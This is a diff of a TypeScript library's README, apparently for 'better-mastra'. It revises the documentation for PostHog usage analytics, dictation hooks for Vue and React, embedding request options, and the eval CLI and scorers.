-`readModelCalls(steps, modelId)` reads the model calls of a turn from what `sinks.usage` hands over (model, tokens, cache tokens, cost, stop reason), `readTurnTraceId(steps)` the trace Mastra gave the turn, and `totalModelCalls(calls)` adds them up. `posthogGenerations` is a ready `sinks.usage` that sends one `$ai_generation` per model call:
+`readModelCalls(steps, modelId)` reads the model calls of a turn from what `sinks.usage` hands over (model, tokens, cache tokens, cost, stop reason), `readTurnTraceId(steps)` the trace Mastra gave the turn, and `totalModelCalls(calls)` adds them up. `toAiGenerationEvent` turns a call into PostHog's `$ai_generation` event:
 
 ```ts
-import { createPostHogCapture, POSTHOG_EU_HOST, posthogGenerations } from 'better-mastra/analytics'
+import { createPostHogCapture, POSTHOG_EU_HOST, readModelCalls, readTurnTraceId, toAiGenerationEvent } from 'better-mastra/analytics'
 
 const capture = createPostHogCapture({
 	apiKey: process.env.POSTHOG_PROJECT_API_KEY, // nothing is sent without one
@@ -605,12 +572,14 @@ const capture = createPostHogCapture({
 })
 
 sinks: {
-	usage: posthogGenerations({
-		capture, // or (event) => posthog.capture(event) with posthog-node
-		provider: 'openrouter',
-		// undefined for a user who must not be tracked
-		identify: (scope, labels) => (scope.analyticsConsent ? { distinctId: scope.userId, sessionId: String(labels.sessionId) } : undefined)
-	})
+	usage: ({ scope, labels, modelId, steps }) => {
+		if (!scope.analyticsConsent) return // a user who must not be tracked
+		const traceId = readTurnTraceId(steps) ?? crypto.randomUUID()
+		for (const call of readModelCalls(steps, modelId)) {
+			// or posthog.capture(event) with posthog-node
+			void capture(toAiGenerationEvent(call, { distinctId: scope.userId, traceId, sessionId: String(labels.sessionId), provider: 'openrouter' }))
+		}
+	}
 }
 ```
 
@@ -626,9 +595,7 @@ import { issueSonioxTemporaryKey } from 'better-mastra/dictation/server'
 app.post('/dictation/key', async () => Response.json(await issueSonioxTemporaryKey({ apiKey: process.env.SONIOX_API_KEY, region: 'eu' })))
 ```
 
-The client uses `useDictation({ locale, requestKey, microphone, onDictated })` from `/react` (React Native: `audioApiMicrophone(() => import('react-native-audio-api'))`) or `/vue` (browser microphone by default). It returns `phase`, `start`, `stop`, `cancel` and the live transcript.
-
-To dictate into a text field, `useDictationField(text, options)` in Vue (`text` a ref, such as a `defineModel`) or `useDictationField({ value, onChangeText }, options)` in React adds `toggle` and `typedOver`. `toggle` starts dictating after the text the field holds and, pressed again, waits for the last words and stops. Each update rewrites only the dictated tail, and any other change to the field (typing, or sending and clearing it) cancels the dictation. `typedOver` is true while the field holds text the dictation did not write, as when Send takes the microphone's place.
+The client dictates into a text field with `useDictationField(text, { locale, requestKey, microphone, onNotice })`: in Vue from `/dictation/vue` (`text` a ref, such as a `defineModel`; the browser microphone by default), in React from `/dictation/react` (`{ value, onChangeText }`; React Native: `audioApiMicrophone(() => import('react-native-audio-api'))`). It returns `phase`, `notice`, `toggle` and `typedOver`, plus `start`, `stop` and `cancel`; `onNotice` gets why a dictation gave no text, for a toast. `toggle` starts dictating after the text the field holds and, pressed again, waits for the last words and stops. Each update rewrites only the dictated tail, and any other change to the field (typing, or sending and clearing it) cancels the dictation. `typedOver` is true while the field holds text the dictation did not write, as when Send takes the microphone's place.
 
 ## Embeddings (`better-mastra/embeddings`)
 
@@ -656,34 +623,17 @@ const query = await embedder.embedQuery(text, undefined, { budgetMs: 450, hedgeA
 const vectors = await embedder.embedMany(chunks, undefined, { abortSignal })
 ```
 
-Every option is opt-in; without them the embedder behaves as before.
+Each option's doc comment says what it does. What is easy to miss:
 
-- `maxInputChars` and `maxInputBytes` cut every input, query or document, before it is sent. The byte cap never cuts inside a character, and since a token covers at least one UTF-8 byte it caps tokens in every language. A query is cached under its cut text.
-- `batchTokenBudget: { tokens, charsPerToken = 3 }` also closes a batch once its estimated tokens (characters / `charsPerToken`) would pass `tokens`. `batchSize` still caps the count.
-- `onRejectedInput` decides what a 400 from the provider does to `embedMany`. `'throw'` (the default) fails the call. `{ kind: 'null' }` splits the batch in halves down to the input at fault, and gives that input `null` while the rest get their vectors; `retryChars` tries it once more cut to that length first. It splits only for a 400 about the text: `isRejectedInput(error)` decides, by default `isRejectedEmbeddingInput`, which reads a 400 whose message or body speaks of the input, its tokens or its length. A 400 about the request, such as an unsupported `dimensions`, throws at once, as do other failures, and so does a batch whose every input comes back rejected. Pass your own `isRejectedInput` when your provider words it otherwise, such as by its error code. With `kind: 'null'`, `embedMany` is typed `(number[] | null)[]`.
-- `telemetry` is passed to the AI SDK's `embed` and `embedMany` as it is. Unset, the AI SDK's default applies, which records inputs and outputs whenever a telemetry integration is registered.
-- `embedQuery(value, context, { budgetMs })` resolves `null` when the vector isn't there within `budgetMs`, or the request failed (logged). The request runs on, reports its usage and fills both caches, so the next page or the same query answers from memory. Without `budgetMs`, `embedQuery` waits and throws as before.
-- `hedgeAfterMs` sends a second request when the first has not answered that long after it went out; the first valid answer wins (a vector of the wrong size does not) and the other is aborted. Set it near your p90 and below `budgetMs`. Concurrent calls share one request, so the call that starts it decides whether it hedges.
-- `queryTimeoutMs` aborts a query's request after that long, and fails it then even if the model ignores the abort, so the next call asks again. Set it with `budgetMs`: a request that never answers would otherwise hold every later call for that query.
-- `queryMaxRetries` sets how often a query's request is retried after a 429 or 5xx, apart from documents, which keep the AI SDK's own. The default is the AI SDK's 2. `queryTimeoutMs` holds across the retries.
-- `onRequest({ kind, inputs, ms, attempt, context, error })` is called as each provider request ends, so an app can log slow queries without a model middleware. `kind` is `'query'` or `'documents'`, `inputs` are the texts sent (after the caps), and `ms` includes the AI SDK's retries. `attempt` is 2 for a hedged second request; the one that lost the race is reported with its abort as `error`. A hook that throws is logged and does not fail the call.
-
-  ```ts
-  onRequest: ({ kind, ms, attempt, error }) => {
-  	if (kind === 'query' && ms > 300) log.warn('Slow query embedding', { ms, attempt, error })
-  }
-  ```
-
-- `embedMany(values, context, { onBatch })` calls `onBatch({ indexes, values, embeddings })` as each batch finishes, so an indexer can save batch by batch instead of holding every vector until the end. `indexes` say where the batch's inputs sit in `values`. An async `onBatch` is awaited, so saves share `concurrency`, and one that throws fails the call.
-
-  ```ts
-  await embedder.embedMany(chunks.map((chunk) => chunk.text), undefined, {
-  	onBatch: ({ indexes, embeddings }) => saveChunks(indexes.map((at, n) => ({ id: chunks[at].id, embedding: embeddings[n] })))
-  })
-  ```
-
-- Every vector the provider returns is checked: it must not be empty, must have `dimensions` values when that is set, and must hold only finite numbers. One that fails (a `NaN`, `Infinity` or a non-number) throws, as a failed request does.
-- `hasCachedQuery(value)` tells whether `embedQuery(value)` answers from this process, from a remembered vector or a request already in flight, so a search can plan for the round trip.
+- `maxInputBytes` never cuts inside a character, and since a token covers at least one UTF-8 byte it caps tokens in every language. A query is cached under its cut text.
+- `onRejectedInput: { kind: 'null' }` splits a batch the provider refused with a 400 in halves down to the input at fault, gives that input `null` and the rest their vectors; `retryChars` tries it once more cut to that length first. It splits only for a 400 about the text, as `isRejectedInput` decides (by default `isRejectedEmbeddingInput`, from the message or body); any other failure throws at once, and so does a batch whose every input is rejected. `embedMany` is then typed `(number[] | null)[]`.
+- Without `telemetry`, the AI SDK records inputs and outputs whenever a telemetry integration is registered.
+- With `budgetMs`, `embedQuery` resolves `null` when the vector is not there in time or the request failed (logged). The request runs on and fills both caches, so the next call answers from memory. Without it, `embedQuery` waits and throws.
+- Concurrent calls for one query share one request, so the call that starts it decides whether it hedges (`hedgeAfterMs`). The first valid answer wins and the other is aborted; `onRequest` reports the hedge as `attempt: 2`, and the loser with its abort as `error`.
+- `queryTimeoutMs` fails the query even when the model ignores the abort, so the next call asks again. Set it with `budgetMs`: a request that never answers would otherwise hold every later call for that query.
+- `onBatch({ indexes, values, embeddings })` lets an indexer save batch by batch. It is awaited, so saves share `concurrency`, and one that throws fails the call.
+- Every vector is checked: not empty, `dimensions` long when that is set, only finite numbers. One that fails throws, as a failed request does.
+- `hasCachedQuery(value)` tells whether `embedQuery(value)` answers from this process, so a search can plan for the round trip.
 
 ## Evals (`better-mastra/evals`)
 
@@ -702,7 +652,7 @@ export default defineEvalConfig({
 ```
 
 ```sh
-bunx --bun better-mastra-evals --suite smoke --model google/gemini-3.5-flash --model anthropic-direct/claude-sonnet-5-5
+bunx --bun better-mastra-evals run --suite smoke --model google/gemini-3.5-flash --model anthropic-direct/claude-sonnet-5-5
 ```
 
 Several `--model` flags print a model comparison; `--compare` diffs against a saved report.
@@ -735,24 +685,7 @@ judge: caseJudge(judge, {
 
 `checkTrace` (the default `check`) counts a call as a write for `expect: { noWrites: true }` when it was held for approval or answered with the dry-run marker, which every tool that is not tier `read` returns in an eval run. Pass `isWrite` for the client actions that edit something; it adds to those, it does not replace them.
 
-For Mastra's own `runEvals` and dataset experiments:
-
-- `createNoToolErrorsScorer()` scores 1 when no tool call failed. A call that waits for the user's approval is the answer's proposal, not a failure, which `checks.noToolErrors()` from `@mastra/evals` counts it as. `readRunOutput(output)` gives `failedCalls` and `waitingCalls` too.
-- `createCalledToolScorer('budget_update')` has the tool's name in its id, so several of them score one run; `checks.calledTool()` scorers share one id and overwrite each other. `createChecksScorer` scores a whole case as one 1 or 0.
-- `createExperimentTask({ agent, prepare })` is an experiment `task` that runs each item with a request context you prepared, as your production turn does. An experiment's agent target builds the context from plain values, so a turn plan or a caller kept beside it is missing.
-
-```ts
-await dataset.startExperiment({
-	task: createExperimentTask({
-		agent,
-		prepare: async ({ groundTruth, metadata }) => {
-			const { requestContext, memory } = await prepareTurnFor(metadata)
-			return { requestContext, memory, toolMocks: mocksOf(groundTruth) }
-		}
-	}),
-	scorers: [createNoToolErrorsScorer(), createCalledToolScorer('budget_update')]
-})
-```
+For Mastra's own `runEvals` and dataset experiments, `readRunOutput(output)` gives `answers`, `calledTools`, `toolResults`, `failedCalls` and `waitingCalls`, where a call waiting for the user's approval is the answer's proposal, not a failure. `traceOfRun(run)` scores a Mastra run with the hard checks. `toolMockOptions(matcher)` serves an item's tool mocks in order, `threadTurnsToDatasetItems` turns chosen turns of a stored thread into dataset items, and `syncDataset` keeps a Mastra dataset equal to the case file.
 
 ## MCP relay (`better-mastra/mcp-relay`)
 
